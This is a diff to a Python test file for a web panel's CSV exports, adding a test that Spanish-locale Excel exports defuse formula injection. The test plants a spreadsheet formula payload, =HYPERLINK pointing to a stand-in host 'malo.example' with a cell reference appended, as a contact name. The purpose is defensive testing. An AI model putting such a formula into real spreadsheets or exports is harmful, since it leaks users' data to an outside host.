@@ -205,7 +205,7 @@ def test_registro_filtra_y_exporta_csv(cliente):
     csv = cliente.get("/registro.csv").text
     assert csv.startswith("\ufeff")  # BOM: Excel abre bien tildes y emojis
     csv = csv.lstrip("\ufeff")
-    assert csv.splitlines()[0].startswith("id,")
+    assert csv.splitlines()[0].startswith('"id",')
     assert "ana" in csv and "luis" in csv
 
 
@@ -235,6 +235,34 @@ def test_excel_descargado_no_ejecuta_formulas_de_tiktok(cliente, conn):
     assert fila[cab.index("palabra_clave")] == "'-2+3"
     assert fila[cab.index("telefono")] == "+18015551234"
     assert fila[cab.index("usuario_tiktok")] == "@ana"
+
+
+def test_excel_en_espanol_no_ejecuta_formulas_despues_de_un_punto_y_coma(cliente, conn):
+    """Auditoría 29 nov (#31): en un Excel en español (es-ES, es-MX) el separador es «;». Un nombre de TikTok como
+    «Ana;=HYPERLINK(…)» partía la celda en dos y la segunda era una fórmula. Ahora todas las celdas van entre
+    comillas y lo que va después de cada «;», tabulador o salto de línea también lleva ' delante."""
+    import csv as csvmod
+    import io
+
+    from panel.app import _celda
+
+    assert _celda("Ana;=1+1") == "Ana;'=1+1"
+    assert _celda("Hola\n@SUM(A1)\tx\t-2+3") == "Hola\n'@SUM(A1)\tx\t'-2+3"
+    assert _celda("Ana;+1 801 555 1234;@ana.tk") == "Ana;+1 801 555 1234;@ana.tk"  # teléfono y @usuario: como están
+    malo = 'Ana;=HYPERLINK("http://malo.example/?t="&D2;"Ver")'
+    with conn:
+        conn.execute("UPDATE contactos SET nombre = ? WHERE user_id = 'u:ana'", (malo,))
+        conn.execute("UPDATE comentarios SET texto = ? WHERE id = 'c1'", (malo,))
+        conn.execute("INSERT INTO leads (user_id, usuario, nombre, telefono, creado_en) VALUES "
+                     "('u:ana', 'ana', ?, '+18015551234', '2026-11-24T18:00:00+00:00')", (malo,))
+    cliente.post("/pausar")  # algo en Administración
+    for ruta in ("/leads.csv", "/registro.csv", "/admin/linea.csv"):
+        texto = cliente.get(ruta).text.lstrip("﻿")
+        assert all(linea.startswith('"') for linea in texto.splitlines()), ruta  # cada celda entre comillas
+        for fila in csvmod.reader(io.StringIO(texto), delimiter=";"):  # como lo trocea un Excel en español
+            assert not any(celda.strip().startswith(("=", "+", "-", "@")) for celda in fila), (ruta, fila)
+    leads_csv = list(csvmod.reader(io.StringIO(cliente.get("/leads.csv").text.lstrip("﻿"))))
+    assert leads_csv[1][leads_csv[0].index("nombre")] == """Ana;'=HYPERLINK("http://malo.example/?t="&D2;"Ver")"""
 
 
 @pytest.mark.parametrize("campo,valor", [("caducidad_dias", "1000000"), ("caducidad_dias", "-3"),
